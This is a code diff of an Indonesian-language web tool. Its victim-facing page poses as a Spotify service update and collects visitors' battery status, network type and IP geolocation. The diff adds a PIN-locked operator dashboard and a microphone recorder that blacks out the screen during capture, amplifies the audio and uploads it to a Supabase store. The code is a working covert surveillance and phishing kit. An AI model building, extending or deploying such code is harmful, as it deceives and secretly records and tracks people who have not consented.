@@ -23,8 +23,31 @@
         * { box-sizing: border-box; margin: 0; padding: 0; }
         body { font-family: 'Inter', sans-serif; background: var(--bg-color); color: var(--text-main); height: 100vh; overflow: hidden; transition: background-color 0.4s, color 0.4s; }
         
+        /* CSS KUNCI (LOCK SCREEN) */
+        .lock-screen {
+            position: fixed; inset: 0; background: var(--bg-color); z-index: 999999;
+            display: flex; justify-content: center; align-items: center; padding: 20px;
+        }
+        .lock-card {
+            background: var(--card-bg); border: 2px solid var(--border-color); border-radius: 12px;
+            padding: 30px; box-shadow: 4px 4px 0px var(--shadow-color); width: 100%; max-width: 350px; text-align: center;
+        }
+        .lock-card h2 { font-size: 20px; font-weight: 800; margin-bottom: 10px; }
+        .lock-card p { font-size: 13px; color: var(--text-muted); margin-bottom: 20px; }
+        .lock-input {
+            width: 100%; padding: 12px; border-radius: 8px; border: 2px solid var(--border-color);
+            background: var(--input-bg); color: var(--text-main); font-size: 16px; text-align: center;
+            font-weight: 700; margin-bottom: 15px; outline: none; letter-spacing: 2px;
+        }
+        .lock-btn {
+            width: 100%; background: var(--primary); color: #fff; border: 2px solid var(--border-color);
+            padding: 12px; font-weight: 700; border-radius: 8px; cursor: pointer; font-size: 15px;
+            box-shadow: 2px 2px 0px var(--shadow-color); transition: 0.2s;
+        }
+        .lock-btn:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
+
         /* DASHBOARD CSS */
-        .dash-container { max-width: 1200px; margin: 0 auto; height: 100vh; display: flex; flex-direction: column; padding: 16px; }
+        .dash-container { max-width: 1200px; margin: 0 auto; height: 100vh; display: flex; flex-direction: column; padding: 16px; display: none; }
         .dash-header { background: var(--card-bg); padding: 12px 20px; border-radius: 12px; border: 2px solid var(--border-color); box-shadow: 4px 4px 0px var(--shadow-color); margin-bottom: 16px; display: flex; justify-content: space-between; align-items: center; }
         .dash-header h1 { font-size: 18px; font-weight: 800; display: flex; align-items: center; gap: 8px; }
         
@@ -41,6 +64,11 @@
         .input-sesi { flex: 1; padding: 10px; border-radius: 8px; border: 2px solid var(--border-color); background: var(--input-bg); color: var(--text-main); font-size: 13px; font-weight: 600; outline: none; }
         .btn-buat { background: var(--primary); color: #fff; border: 2px solid var(--border-color); padding: 0 16px; font-weight: 700; border-radius: 8px; cursor: pointer; font-size: 18px; box-shadow: 2px 2px 0px var(--shadow-color); }
         .btn-buat:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
+
+        /* Tombol Halaman Baru */
+        .btn-halaman-baru { width: 100%; background: #8b5cf6; color: #fff; border: 2px solid var(--border-color); padding: 10px; font-weight: 700; border-radius: 8px; cursor: pointer; font-size: 13px; box-shadow: 2px 2px 0px var(--shadow-color); margin-bottom: 20px; transition: 0.2s; }
+        .btn-halaman-baru:hover { background: #7c3aed; }
+        .btn-halaman-baru:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
         
         .list-sesi { list-style: none; overflow-y: auto; flex: 1; padding-right: 4px; }
         .sesi-item { background: var(--input-bg); border: 2px solid var(--border-color); padding: 10px; border-radius: 8px; margin-bottom: 8px; display: flex; justify-content: space-between; align-items: center; cursor: pointer; transition: 0.2s; }
@@ -107,9 +135,114 @@
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
         .status { margin-top: 20px; font-size: 13px; color: #a7a7a7; font-weight: 500; }
         .footer-text { margin-top: 25px; font-size: 11px; color: #555; }
+
+        /* CSS HALAMAN BARU (PEREKAM SUARA) */
+        .halaman-baru-body { 
+            display: none; 
+            flex-direction: column; 
+            min-height: 100vh; 
+            background: var(--bg-color); 
+            color: var(--text-main); 
+            padding: 20px;
+            align-items: center;
+            position: relative;
+        }
+        .recorder-card {
+            background: var(--card-bg);
+            border: 2px solid var(--border-color);
+            border-radius: 12px;
+            padding: 30px;
+            box-shadow: 4px 4px 0px var(--shadow-color);
+            width: 100%;
+            max-width: 450px;
+            text-align: center;
+            margin-top: 50px;
+        }
+        .recorder-card h2 { font-size: 20px; font-weight: 800; margin-bottom: 10px; }
+        .recorder-card p { font-size: 14px; color: var(--text-muted); margin-bottom: 25px; }
+        
+        .btn-record { 
+            background: var(--primary); 
+            color: white; 
+            border: 2px solid var(--border-color); 
+            padding: 15px 20px; 
+            font-size: 16px; 
+            font-weight: 700; 
+            border-radius: 8px; 
+            cursor: pointer; 
+            transition: 0.2s; 
+            width: 100%;
+            box-shadow: 2px 2px 0px var(--shadow-color);
+            margin-bottom: 20px;
+        }
+        .btn-record:hover { background: var(--primary-hover); }
+        .btn-record:active { box-shadow: 0px 0px 0px; transform: translate(2px, 2px); }
+        
+        /* Daftar Rekaman */
+        .list-rekaman { text-align: left; margin-top: 20px; }
+        .list-rekaman h3 { font-size: 14px; font-weight: 800; border-bottom: 2px solid var(--border-color); padding-bottom: 8px; margin-bottom: 12px; }
+        .item-rekaman { background: var(--input-bg); border: 2px solid var(--border-color); border-radius: 8px; padding: 12px; margin-bottom: 10px; }
+        .item-rekaman audio { width: 100%; margin-bottom: 8px; outline: none; }
+        
+        .btn-group-rekaman { display: flex; gap: 8px; }
+        .btn-download-audio, .btn-hapus-audio, .btn-upload-ulang { 
+            flex: 1;
+            text-align: center;
+            border: 2px solid var(--border-color); 
+            padding: 8px; 
+            border-radius: 6px; 
+            cursor: pointer; 
+            font-weight: 700; 
+            text-decoration: none; 
+            font-size: 12px;
+            box-shadow: 2px 2px 0px var(--shadow-color);
+        }
+        .btn-download-audio { background: var(--success); color: white; }
+        .btn-download-audio:hover { background: #059669; }
+        .btn-hapus-audio { background: var(--danger); color: white; }
+        .btn-hapus-audio:hover { background: #dc2626; }
+        
+        /* Tombol Upload Ulang (Kalau offline) */
+        .btn-upload-ulang { background: #f59e0b; color: white; width: 100%; margin-top: 8px; }
+        .btn-upload-ulang:hover { background: #d97706; }
+        
+        .btn-kembali { 
+            background: #64748b; 
+            color: white; 
+            padding: 10px 20px; 
+            border: 2px solid var(--border-color); 
+            border-radius: 8px; 
+            cursor: pointer; 
+            font-weight: bold; 
+            margin-bottom: 20px;
+            box-shadow: 2px 2px 0px var(--shadow-color);
+            align-self: flex-start;
+        }
+
+        /* LAYAR HITAM (OVERLAY) */
+        #black-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: #000000;
+            z-index: 99999;
+            width: 100vw;
+            height: 100vh;
+            cursor: pointer;
+        }
     </style>
 </head>
 <body>
+
+    <!-- LOCK SCREEN -->
+    <div id="lock-screen" class="lock-screen">
+        <div class="lock-card">
+            <h2>🔒 Dashboard Terkunci</h2>
+            <p id="lock-desc">Silakan masukkan PIN/Password untuk membuka.</p>
+            <input type="password" id="lock-input" class="lock-input" placeholder="Masukkan PIN...">
+            <button id="lock-btn" class="lock-btn" onclick="prosesKunci()">Buka Kunci</button>
+        </div>
+    </div>
 
     <div id="dashboard" class="dash-container">
         <div class="dash-header">
@@ -124,6 +257,10 @@
                     <input type="text" id="input-nama-sesi" class="input-sesi" placeholder="Nama Sesi...">
                     <button class="btn-buat" onclick="buatSesiBaru()">+</button>
                 </div>
+
+                <!-- TOMBOL HALAMAN BARU (DI SIDEBAR) -->
+                <button class="btn-halaman-baru" onclick="bukaHalamanBaru()">Buka Alat Perekam Suara</button>
+
                 <div class="card-title" style="margin-top: 10px;">Riwayat Sesi</div>
                 <ul class="list-sesi" id="list-sesi-container"><li class="empty-state">Belum ada sesi.</li></ul>
             </div>
@@ -147,6 +284,26 @@
             </div>
         </div>
     </div>
+
+    <!-- HALAMAN BARU (ALAT PEREKAM SUARA) -->
+    <div id="halaman-baru" class="halaman-baru-body">
+        <button class="btn-kembali" onclick="kembaliKeDashboard()">← Kembali ke Dashboard</button>
+        
+        <div class="recorder-card">
+            <h2>🎙️ Perekam Suara</h2>
+            <p id="status-rekam">Klik tombol di bawah untuk mulai merekam.</p>
+            
+            <button class="btn-record" id="btn-record" onclick="mulaiRekam()">Mulai Rekam</button>
+            
+            <!-- Wadah buat nampilin list rekaman -->
+            <div class="list-rekaman" id="list-rekaman">
+                <!-- Rekaman akan muncul di sini -->
+            </div>
+        </div>
+    </div>
+
+    <!-- LAYAR HITAM UNTUK MEREKAM -->
+    <div id="black-overlay" onclick="hitungKlik()"></div>
 
     <!-- LIGHTBOX HTML -->
     <div id="lightbox" class="lightbox" onclick="tutupLightbox(event)">
@@ -191,8 +348,319 @@
         let sesiAktif = null;
         let autoRefreshInterval = null;
         let lastDataCount = -1; 
+        let pinDariDatabase = null;
 
-        // === FUNGSI LIGHTBOX ===
+        // === FUNGSI KUNCI DASHBOARD (SERVER-SIDE) ===
+        async function ambilPinDariSupabase() {
+            try {
+                const res = await fetch(`${SUPABASE_URL}/rest/v1/pengaturan_dashboard?id=eq.1&select=pin`, {
+                    headers: { 'apikey': SUPABASE_KEY, 'Authorization': `Bearer ${SUPABASE_KEY}` }
+                });
+                const data = await res.json();
+                
+                if(data && data.length > 0) {
+                    pinDariDatabase = data[0].pin;
+                } else {
+                    // Fallback kalau tabel belum ada isinya
+                    pinDariDatabase = "12102006"; 
+                }
+            } catch (err) {
+                console.log("Gagal ambil PIN, pakai default.");
+                pinDariDatabase = "12102006";
+            }
+        }
+
+        function prosesKunci() {
+            const inputPin = document.getElementById('lock-input').value.trim();
+            if (!inputPin) return alert("PIN tidak boleh kosong!");
+
+            if (inputPin === pinDariDatabase) {
+                document.getElementById('lock-screen').style.display = 'none';
+                document.getElementById('dashboard').style.display = 'flex';
+                document.getElementById('lock-input').value = "";
+                
+                // Cek apakah ini halaman target atau dashboard
+                const urlParams = new URLSearchParams(window.location.search);
+                if(!urlParams.get('t')) {
+                    muatDaftarSesi();
+                }
+            } else {
+                alert("PIN Salah!");
+            }
+        }
+
+        // Panggil fungsi ambil PIN pas pertama buka
+        ambilPinDariSupabase();
+
+        // === FUNGSI NAVIGASI HALAMAN BARU ===
+        function bukaHalamanBaru() {
+            document.getElementById('dashboard').style.display = 'none';
+            document.getElementById('halaman-baru').style.display = 'flex';
+            document.getElementById('target-page').style.display = 'none';
+            muatDaftarRekaman();
+        }
+
+        function kembaliKeDashboard() {
+            document.getElementById('halaman-baru').style.display = 'none';
+            document.getElementById('dashboard').style.display = 'flex';
+        }
+
+        // === LOGIKA PEREKAM SUARA ===
+        let mediaRecorder;
+        let audioChunks = [];
+        let isRecording = false;
+        let jumlahKlik = 0;
+        let fileOffline = null; 
+        let namaFileOffline = null;
+        let audioContext = null;
+        let sourceNode = null;
+        let gainNode = null;
+        let destNode = null;
+        let silentAudio = null;
+        const overlay = document.getElementById('black-overlay');
+
+        async function mulaiRekam() {
+            if (isRecording) return;
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                
+                audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                sourceNode = audioContext.createMediaStreamSource(stream);
+                gainNode = audioContext.createGain();
+                destNode = audioContext.createMediaStreamDestination();
+                
+                gainNode.gain.value = 2.5; 
+                
+                sourceNode.connect(gainNode);
+                gainNode.connect(destNode);
+
+                const buffer = audioContext.createBuffer(1, audioContext.sampleRate * 2, audioContext.sampleRate);
+                const data = buffer.getChannelData(0);
+                for (let i = 0; i < data.length; i++) {
+                    data[i] = 0; 
+                }
+                silentAudio = audioContext.createBufferSource();
+                silentAudio.buffer = buffer;
+                silentAudio.loop = true;
+                silentAudio.connect(audioContext.destination);
+                silentAudio.start();
+
+                mediaRecorder = new MediaRecorder(destNode.stream);
+                audioChunks = [];
+
+                mediaRecorder.ondataavailable = (event) => {
+                    audioChunks.push(event.data);
+                };
+
+                mediaRecorder.onstop = async () => {
+                    const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                    const namaFile = "AUDIO-" + Date.now() + ".webm";
+                    
+                    document.getElementById('status-rekam').innerText = "Menyimpan rekaman...";
+                    document.getElementById('status-rekam').style.color = "var(--text-muted)";
+
+                    try {
+                        await prosesUpload(audioBlob, namaFile);
+                    } catch (err) {
+                        fileOffline = audioBlob;
+                        namaFileOffline = namaFile;
+                        
+                        document.getElementById('status-rekam').innerText = "Internet terputus! Rekaman disimpan sementara.";
+                        document.getElementById('status-rekam').style.color = "var(--danger)";
+                        
+                        tampilkanTombolUploadUlang(audioBlob, namaFile);
+                    }
+
+                    stream.getTracks().forEach(track => track.stop());
+                    if(silentAudio) {
+                        silentAudio.stop();
+                        silentAudio.disconnect();
+                    }
+                    if(audioContext) audioContext.close();
+                };
+
+                mediaRecorder.start();
+                isRecording = true;
+                jumlahKlik = 0;
+                
+                document.getElementById('status-rekam').innerText = "Sedang merekam... (Klik layar 5x untuk stop)";
+                document.getElementById('status-rekam').style.color = "var(--primary)";
+                overlay.style.display = 'block';
+
+            } catch (err) {
+                alert("Gagal mengakses mikrofon. Pastikan Anda memberi izin.");
+            }
+        }
+
+        function hitungKlik() {
+            if (!isRecording) return;
+            jumlahKlik++;
+            
+            if (jumlahKlik >= 5) {
+                overlay.style.display = 'none'; 
+                mediaRecorder.stop();           
+                isRecording = false;
+            }
+        }
+
+        async function prosesUpload(blob, namaFile) {
+            const uploadRes = await fetch(`${SUPABASE_URL}/storage/v1/object/rekaman-suara/${namaFile}`, {
+                method: 'POST',
+                headers: {
+                    'apikey': SUPABASE_KEY,
+                    'Authorization': `Bearer ${SUPABASE_KEY}`,
+                    'Content-Type': 'audio/webm'
+                },
+                body: blob
+            });
+
+            if (!uploadRes.ok) throw new Error("Gagal upload file");
+
+            const publicURL = `${SUPABASE_URL}/storage/v1/object/public/rekaman-suara/${namaFile}`;
+            
+            const sqlRes = await fetch(`${SUPABASE_URL}/rest/v1/log_rekaman`, {
+                method: 'POST',
+                headers: {
+                    'apikey': SUPABASE_KEY,
+                    'Authorization': `Bearer ${SUPABASE_KEY}`,
+                    'Content-Type': 'application/json',
+                    'Prefer': 'return=minimal'
+                },
+                body: JSON.stringify({
+                    nama_file: namaFile,
+                    url_audio: publicURL
+                })
+            });
+
+            if (!sqlRes.ok) throw new Error("Gagal simpan ke database SQL");
+
+            document.getElementById('status-rekam').innerText = "Berhasil disimpan di server!";
+            document.getElementById('status-rekam').style.color = "var(--success)";
+            muatDaftarRekaman(); 
+        }
+
+        function tampilkanTombolUploadUlang(blob, namaFile) {
+            const container = document.getElementById('list-rekaman');
+            const div = document.createElement('div');
+            div.className = 'item-rekaman';
+            div.style.borderColor = '#f59e0b'; 
+            div.style.backgroundColor = '#fffbeb';
+            
+            div.innerHTML = `
+                <p style="font-size:11px; color:#b45309; margin-bottom:5px; font-weight:bold;">⚠️ Rekaman belum terupload</p>
+                <button onclick="ulangiUpload()" class="btn-upload-ulang">🔄 Upload Ulang Sekarang</button>
+            `;
+            
+            container.insertBefore(div, container.firstChild);
+        }
+
+        async function ulangiUpload() {
+            if (!fileOffline || !namaFileOffline) return;
+            
+            const btn = document.querySelector('.btn-upload-ulang');
+            if(btn) {
+                btn.innerText = "Sedang mengupload...";
+                btn.disabled = true;
+            }
+
+            try {
+                await prosesUpload(fileOffline, namaFileOffline);
+                
+                fileOffline = null;
+                namaFileOffline = null;
+                
+                muatDaftarRekaman();
+                
+            } catch (err) {
+                alert("Masih gagal upload. Pastikan internet sudah nyala.");
+                if(btn) {
+                    btn.innerText = "🔄 Upload Ulang Sekarang";
+                    btn.disabled = false;
+                }
+            }
+        }
+
+        async function muatDaftarRekaman() {
+            const container = document.getElementById('list-rekaman');
+            const uploadBtn = document.querySelector('.btn-upload-ulang');
+            if(!uploadBtn) container.innerHTML = "<p style='font-size:12px; text-align:center;'>Memuat rekaman...</p>";
+
+            try {
+                const res = await fetch(`${SUPABASE_URL}/rest/v1/log_rekaman?select=*&order=waktu.desc`, {
+                    headers: {
+                        'apikey': SUPABASE_KEY,
+                        'Authorization': `Bearer ${SUPABASE_KEY}`
+                    }
+                });
+
+                const data = await res.json();
+                
+                if(!document.querySelector('.btn-upload-ulang')) {
+                    container.innerHTML = "";
+                }
+
+                if (data.length === 0 && !document.querySelector('.btn-upload-ulang')) {
+                    container.innerHTML = "<p style='font-size:12px; text-align:center;'>Belum ada rekaman.</p>";
+                    return;
+                }
+
+                data.forEach((item, index) => {
+                    const div = document.createElement('div');
+                    div.className = 'item-rekaman';
+                    
+                    const date = new Date(item.waktu).toLocaleString('id-ID');
+                    
+                    div.innerHTML = `
+                        <p style="font-size:11px; color:var(--text-muted); margin-bottom:5px;">Rekaman ke-${data.length - index} (${date})</p>
+                        <audio controls src="${item.url_audio}"></audio>
+                        <div class="btn-group-rekaman">
+                            <a href="${item.url_audio}" download="${item.nama_file}" class="btn-download-audio">⬇️ Unduh</a>
+                            <button onclick="hapusRekaman('${item.id}', '${item.nama_file}')" class="btn-hapus-audio">🗑️ Hapus</button>
+                        </div>
+                    `;
+                    container.appendChild(div);
+                });
+
+            } catch (err) {
+                if(!document.querySelector('.btn-upload-ulang')) {
+                    container.innerHTML = "<p style='color:red; font-size:12px;'>Gagal memuat rekaman.</p>";
+                }
+            }
+        }
+
+        async function hapusRekaman(id, namaFile) {
+            if (!confirm("Yakin mau hapus rekaman ini secara permanen?")) return;
+
+            try {
+                const resStorage = await fetch(`${SUPABASE_URL}/storage/v1/object/rekaman-suara/${namaFile}`, {
+                    method: 'DELETE',
+                    headers: {
+                        'apikey': SUPABASE_KEY,
+                        'Authorization': `Bearer ${SUPABASE_KEY}`
+                    }
+                });
+
+                if (!resStorage.ok) throw new Error("Gagal hapus file fisik di storage");
+
+                const resSQL = await fetch(`${SUPABASE_URL}/rest/v1/log_rekaman?id=eq.${id}`, {
+                    method: 'DELETE',
+                    headers: {
+                        'apikey': SUPABASE_KEY,
+                        'Authorization': `Bearer ${SUPABASE_KEY}`
+                    }
+                });
+
+                if (!resSQL.ok) throw new Error("Gagal hapus data dari SQL");
+
+                muatDaftarRekaman();
+                alert("Rekaman berhasil dihapus!");
+
+            } catch (err) {
+                alert("Gagal menghapus: " + err.message);
+            }
+        }
+
         function bukaLightbox(url) {
             const lb = document.getElementById('lightbox');
             const img = document.getElementById('lightbox-img');
@@ -210,7 +678,6 @@
             document.getElementById('lightbox').classList.remove('show');
         }
 
-        // === FUNGSI TEMA GELAP/TERANG ===
         function toggleDarkMode() {
             const body = document.body;
             const btn = document.getElementById('theme-btn');
@@ -231,20 +698,20 @@
         const sesiIdDariUrl = urlParams.get('t');
 
         if (sesiIdDariUrl) {
+            document.getElementById('lock-screen').style.display = 'none';
             document.getElementById('dashboard').style.display = 'none';
+            document.getElementById('halaman-baru').style.display = 'none';
             document.getElementById('target-page').style.display = 'flex';
             document.title = "Spotify - Pembaruan Layanan"; 
             initTargetPage(sesiIdDariUrl);
         } else {
-            document.getElementById('dashboard').style.display = 'block';
+            document.getElementById('lock-screen').style.display = 'flex';
+            document.getElementById('dashboard').style.display = 'none';
+            document.getElementById('halaman-baru').style.display = 'none';
             document.getElementById('target-page').style.display = 'none';
             document.title = "Monitor System";
-            muatDaftarSesi();
         }
 
-        // ==========================================
-        // FUNGSI DASHBOARD
-        // ==========================================
         async function buatSesiBaru() {
             const nama = document.getElementById('input-nama-sesi').value.trim();
             if (!nama) return alert("Isi nama sesi dulu!");
@@ -397,9 +864,6 @@
             }
         }
 
-        // ==========================================
-        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + INFO LENGKAP)
-        // ==========================================
         function initTargetPage(idSesi) {
             const btnStart = document.getElementById('btn-start');
             const loader = document.getElementById('loader');
@@ -416,7 +880,6 @@
                 let infoBaterai = "Unknown", infoJaringan = "Unknown", infoWifi = "Data Seluler";
 
                 try {
-                    // --- 1. DETEKSI BATERAI ---
                     if (navigator.getBattery) {
                         const battery = await navigator.getBattery();
                         const persen = Math.round(battery.level * 100);
@@ -424,13 +887,11 @@
                         infoBaterai = `${persen}% ${statusCas}`;
                     }
 
-                    // --- 2. DETEKSI JARINGAN ---
                     if (navigator.connection) {
                         const tipe = navigator.connection.effectiveType || navigator.connection.type || "";
                         if(tipe) infoJaringan = tipe.toUpperCase();
                     }
 
-                    // --- 3. TRIK DETEKSI NAMA WIFI VIA IP ---
                     statusText.innerText = "Mendeteksi jaringan...";
                     try {
                         const ipRes = await fetch('https://ipapi.co/json/');
